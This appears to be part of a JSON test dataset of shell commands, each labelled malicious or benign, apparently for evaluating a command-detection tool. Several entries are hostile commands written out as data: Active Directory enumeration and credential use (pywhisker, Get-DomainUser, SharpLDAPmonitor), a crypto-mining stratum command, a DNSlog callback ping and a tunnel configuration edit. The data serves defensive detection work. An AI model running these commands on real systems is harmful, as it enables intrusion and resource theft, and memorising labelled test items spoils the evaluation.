+    "command": "sh c usr sbin vls_decrypt a8mIx9FYTXeG7pKFvevxxLg5ORdRnrqi9gCqWDwy0BTp18yzSsECuXbwAnCS09gYlxtuBuKn6Q8Gep54G5dIn1hoMSWUf77fd OU lw9TRVqe4VwaEBPd62H1XfpZUnuZu4EFzaM8lolaikphF9sOWngfxP 2cWlDMTBaWsRE2GaRteDAVHE3I0WCoOihkIIlfpWq3Ztuoao4iCAY5 7YTLwRqkryD HJNXnbbRILUmz CfIxpGsPgP0XtLEHXyEN7QTEmBV99tVQIPSOuC2pmwMbWFsnem22X5mPpFItf541xW7H2ULeZs32zQAMBVOc9pbzucbzZLKWl6ZmsTOZ2Gj6bsBliiJXLuqCT6FljVsjFGLloKvt26OvnIhkAkJkhzVFFwzZ8OusLhQDGo2Lka geCmGL4n87Oz6K33ZoNHyUbHSgH4svDMkPslhFgWxZsA2SyfBJJY GxE8H2HLFhC7W7cABr 0r03bcVTkIxL FNz A4dIngLx dKYDNEflplUQ8dmVerJ6CKOWjUbUoGvLGhd QdePyZkMvKI0 jTzk2r8dLP2GZ ySgQ5d31lehvtl wDTT5InSJ3mby0AMMC2is68cGQLj6m HA5kNyrx9ckEh1ygTb9orpPJNGk8XG2C8c9Qr9zaifHHMJMGsL6NR6nVwSHxm EK8azO8Tl787pnlERrZMqvDgMDz YKY30 yslsqoGmcXGhb9okRjr5ySEKHPue1ET0I67SSUmDi2Y4qOnSmyH Yo3lsH1qYmGYlQlLyofWSBqhDsGEe hBtOFn4uE5F47VGv0KRxBOeVZZdZ5d0ZHHBHT 5su3ITffAnN3NNjsvWcJJ3raNUUW7 1icMJ2HBTEkzhruMqBlzz6x7FTFvKW9mLJV5jimEA28ZwTh80I6zRO47aeQZOhWmzOKrwb4YzejXqL7c5HpQ7in 5aq6N9yQE nc jb66KQ7RZxkP1c52TJdu1KeyaePnNcn",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "ping n 3 09bb ac1013cb oqli8tp9 ser dnslog bid ping c 3 09bb ac1013cb oqli8tp9 ser dnslog bid",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "sudo vim root app frp frp_0 33 0_linux_amd64 frpc ini",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "python3 pywhisker py d test local u john p password123 target user2 action list dc ip 10 10 10 1 ",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": " python3 a kawpow o stratum tcp 127 0 0 1 2272 u RFEnUNKo1m2S3LZvhHGdtJ6qBQzmSYPmMg 36eivisidkar7 0",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "chmod a x data0 dfs tmp nm local dir usercache bdp appcache application_",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "python3 reg py test local john password123 10 10 10 1 query keyName HKLM SOFTWARE Policies Microsoft Windows s",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "Get DomainUser Domain test local DomainController 10 10 10 1",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "sh c echo NAME STATE CPU sec CPU MEM k MEM MAXMEM k MAXMEM VCPUS NETS NETTX k NETRX k VBDS VBD_OO VBD_RD VBD_WR VBD_RSECT VBD_WSECT SSID Domain 0 r 41191206 0 0 8388608 1 6 no limit n a 6 0 0 0 0 0 0 0 0 0 0 i 00000F97 b 16058 0 0 8376388 1 6 8407040 1 6 4 1 26005 24750 3 0 602321 1180604 31376270 31229115 0 i 00000FCD b 20324 0 0 8376388 1 6 8407040 1 6 4 1 52704 38237 3 0 958003 1251305 32201982 34117950 0 i 000010CA r 172019 0 0 8376388 1 6 8407040 1 6 4 1 58235 27557 6 0 266099 684990 12429884 12412462 0 i 0000114C b 9952 0 0 8376388 1 6 8407040 1 6 4 1 28718 25386 3 0 193291 760979 9854124 19723276 0 i 000016AC b 15993 0 ",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "SharpLDAPmonitor exe dcip 10 10 10 1 user TEST local john pass password123",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": " bin sh c tmp CVU_19 0 0 0 0_resource exectask sh runexe bin ping 19 128 219 218 c 1 w3",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": " bin grep Dorg jboss boot log file",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "chmod a x tmp spark 6b30786d 6c44 4737 985b 75f8b45af3f3 userFiles 11ea14c1 f083 4c55 bb19 67e7e7d70f84 xmlpull 1 1 3 1 jar",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": " addkey c",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "sh c usr sbin vls_decrypt Zn8LHMgySMVfXSyZUJt1TX8v1j66KR1oGoMTo283tYEkoQ172GJoDW1j15TtxpNfR rfXynwfKX4mKe92fFwNbGWVo7OiLNjGwQ7qlolG62Rb4WmawbVPXSL30EfyfyrEHdNNfSyioRKS0 nc qAtzVDKmMy6WdJhDjnT2CFzUxPC1raP7dKrRNUqFmH7c52kOFz57iAOBPn4DbPImpyJ7qpRskwFV24kCiLm3DfdaU8c7JQ P4OzZCDE6mrtJrio9d0BJUBgAQ897UxRKX9nQMdhcFGDkhrhznm0HwSI yqwfK9tJk3hGQ3245 uAE2q6z37ZrRdxby1HRmkuTDH0CvXWNNfgEuAWscZcvWrDuaQrxkD3cg0I7Dg9rREfumos4V6RvKiIuFqlIoXWJor3U2X fhXJo7Klb7mvOk AbF1n tK8fV2GzFSz fa7v1Eergg3o8mYU2pKAUIYNnCQN6M90swOgRfMT9TLs2x aB1R2iFSwmMH3wB haMKjtD1 vaWGX4Ne43G21eHDUsV2T7UgOP1GQJ0Ul45DFawjgJ9O6a7SKrP0bQVLssfqkiUacuoRvkqJh LJeDAYOzRORyVXnWntz83RG5mlaDTbHBDnGYlEKj7RBCnCDpbHEFERIkZzo TdIUH9 9PLOI7 F7a EqwYHfIB7Rlyk8mjJ9DNniF2 AZ7zewhzX4WmY7FaslUI RrlNoqa52sgC m9C544859BrnXOCaQr9JWAA== etc sinfor vls vls_crypto_private key",
+    "user": "test_user",
+    "ground_truth": "malicious"
+  },
+  {
+    "command": "mysql h10 26 34 130 P9030 ugxtadmin px xxxxx s e select group_concat concat truncate table ecommerce t_ocr_selling_point_analyzed_formal partition p_ replace crawl_date as out_sql from select crawl_date from ecommerce t_ocr_selling_point_analyzed_formal where crawl_date between 2023 08 01 and 2023 08 07 or crawl_date in 2022 08 07 group by crawl_date t1",
+    "user": "test_user",
+    "ground_truth": "benign"
+  },
+  {
+    "command": "ps p 1245 o pid=",
+    "user": "test_user",
+    "ground_truth": "benign"
+  }
+]
